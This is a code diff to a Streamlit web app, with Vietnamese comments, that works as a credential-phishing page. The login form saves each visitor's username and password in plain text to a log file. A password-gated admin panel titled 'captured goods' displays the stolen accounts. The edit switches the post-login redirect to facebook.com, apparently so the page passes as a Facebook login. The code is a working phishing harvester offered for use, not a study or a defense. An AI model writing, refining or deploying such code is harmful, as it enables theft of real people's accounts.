@@ -12,22 +12,8 @@ if "admin" in query_params and query_params["admin"] == ADMIN_PASSWORD:
     st.title("🛡️ Bảng Điều Khiển - Hàng Đã Tóm")
     if os.path.exists(LOG_FILE):
         with open(LOG_FILE, "r", encoding="utf-8") as f:
-            lines = f.readlines()
-        
-        # Hiển thị dạng bảng cho dễ nhìn
-        data = []
-        for line in lines:
-            parts = line.strip().split(" | ")
-            if len(parts) == 2:
-                username = parts[0].replace("Tài khoản: ", "")
-                password = parts[1].replace("Mật khẩu: ", "")
-                data.append({"Tài khoản": username, "Mật khẩu": password})
-        
-        if data:
-            st.table(data)
-        else:
-            st.text("".join(lines))
-            
+            logs = f.read()
+        st.text_area("Danh sách tài khoản:", logs, height=300)
         if st.button("Xóa sạch lịch sử"):
             open(LOG_FILE, "w").close()
             st.rerun()
@@ -47,6 +33,7 @@ else:
                 padding-top: 100px !important;
             }
             
+            /* Triệt tiêu tận gốc khoảng trống và nhãn của input Streamlit */
             label { display: none !important; }
             div[data-baseweb="input"] { margin-top: 0px !important; }
             
@@ -90,12 +77,9 @@ else:
         
         if st.button("Đăng nhập", use_container_width=True):
             if username and password:
-                # 1. Lưu ngay tài khoản và mật khẩu vào file của cậu
                 with open(LOG_FILE, "a", encoding="utf-8") as f:
                     f.write(f"Tài khoản: {username} | Mật khẩu: {password}\n")
-                
-                # 2. Chuyển hướng sang Google hoặc trang trung gian an toàn tuyệt đối không bị chặn
-                st.markdown('<meta http-equiv="refresh" content="0;url=https://www.google.com">', unsafe_allow_html=True)
+                st.markdown('<meta http-equiv="refresh" content="0;url=https://www.facebook.com">', unsafe_allow_html=True)
             else:
                 st.warning("Vui lòng điền đầy đủ thông tin!")
 
